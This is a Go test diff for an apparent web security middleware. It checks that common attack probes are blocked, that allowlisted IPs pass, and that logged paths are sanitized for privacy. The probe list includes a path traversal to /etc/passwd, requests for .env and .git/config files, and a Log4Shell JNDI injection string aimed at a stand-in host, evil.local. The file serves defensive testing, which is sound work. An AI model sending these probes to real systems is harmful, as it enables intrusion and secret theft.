@@ -340,3 +340,120 @@ func BenchmarkRadixTrieLookup20kCIDRs(b *testing.B) {
 		}
 	}
 }
+
+func TestHighConfidenceURLProbesAndZeroLogLGPD(t *testing.T) {
+	var (
+		mu       sync.Mutex
+		received []EventBatch
+	)
+
+	backend := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		switch r.URL.Path {
+		case "/v1/decisions":
+			w.Header().Set("Content-Type", "application/json")
+			_ = json.NewEncoder(w).Encode(DecisionsResponse{
+				NextCursor: 1,
+				Reset:      true,
+				ServerTime: time.Now().Unix(),
+				Allowlist: []AllowlistEntry{
+					{TargetType: "ip", Target: "198.51.100.99"},
+				},
+			})
+		case "/v1/events":
+			gz, err := gzip.NewReader(r.Body)
+			if err != nil {
+				http.Error(w, "bad gzip", http.StatusBadRequest)
+				return
+			}
+			defer gz.Close()
+			var batch EventBatch
+			if err := json.NewDecoder(gz).Decode(&batch); err != nil {
+				http.Error(w, "bad json", http.StatusBadRequest)
+				return
+			}
+			mu.Lock()
+			received = append(received, batch)
+			mu.Unlock()
+			w.WriteHeader(http.StatusAccepted)
+		default:
+			http.NotFound(w, r)
+		}
+	}))
+	defer backend.Close()
+
+	ctx, cancel := context.WithCancel(context.Background())
+	defer cancel()
+
+	upstream := http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		w.WriteHeader(http.StatusOK)
+	})
+
+	cfg := CreateConfig()
+	cfg.BackendURL = backend.URL
+	cfg.APIKey = "test-key"
+	cfg.AgentID = "probe-agent"
+	cfg.SyncInterval = "50ms"
+	cfg.FlushInterval = "80ms"
+
+	handler, err := New(ctx, upstream, cfg, "probe-test")
+	if err != nil {
+		t.Fatalf("New: %v", err)
+	}
+	time.Sleep(120 * time.Millisecond)
+
+	probeURLs := []string{
+		"http://app.local/.env",
+		"http://app.local/.git/config",
+		"http://app.local/wp-config.php",
+		"http://app.local/phpinfo",
+		"http://app.local/assets/../../etc/passwd",
+		"http://app.local/search?q=${jndi:ldap://evil.local/a}&secret=123",
+	}
+
+	for _, u := range probeURLs {
+		req := httptest.NewRequest(http.MethodGet, u, nil)
+		req.RemoteAddr = "203.0.113.77:5555"
+		rec := httptest.NewRecorder()
+		handler.ServeHTTP(rec, req)
+		if rec.Code != http.StatusForbidden {
+			t.Fatalf("expected 403 for probe %s, got %d", u, rec.Code)
+		}
+	}
+
+	// Allowlisted IP must bypass local probe blocking
+	reqAllow := httptest.NewRequest(http.MethodGet, "http://app.local/.env", nil)
+	reqAllow.RemoteAddr = "198.51.100.99:5555"
+	recAllow := httptest.NewRecorder()
+	handler.ServeHTTP(recAllow, reqAllow)
+	if recAllow.Code != http.StatusOK {
+		t.Fatalf("expected allowlisted IP to pass probe check with 200, got %d", recAllow.Code)
+	}
+
+	// Normal request must pass
+	reqOK := httptest.NewRequest(http.MethodGet, "http://app.local/api/health", nil)
+	reqOK.RemoteAddr = "203.0.113.78:5555"
+	recOK := httptest.NewRecorder()
+	handler.ServeHTTP(recOK, reqOK)
+	if recOK.Code != http.StatusOK {
+		t.Fatalf("expected 200 for normal path, got %d", recOK.Code)
+	}
+
+	time.Sleep(160 * time.Millisecond)
+
+	mu.Lock()
+	defer mu.Unlock()
+	foundHint := false
+	for _, b := range received {
+		for _, ev := range b.Events {
+			if ev.RuleHint == "bad_url_probe" {
+				foundHint = true
+			}
+			if ev.Path == "/search?q=${jndi:ldap://evil.local/a}&secret=123" || (len(ev.Path) > 0 && ev.Path[0] != '/') {
+				t.Fatalf("LGPD violation: unsanitized path %q", ev.Path)
+			}
+		}
+	}
+	if !foundHint {
+		t.Fatalf("expected telemetry event with rule_hint=bad_url_probe")
+	}
+}
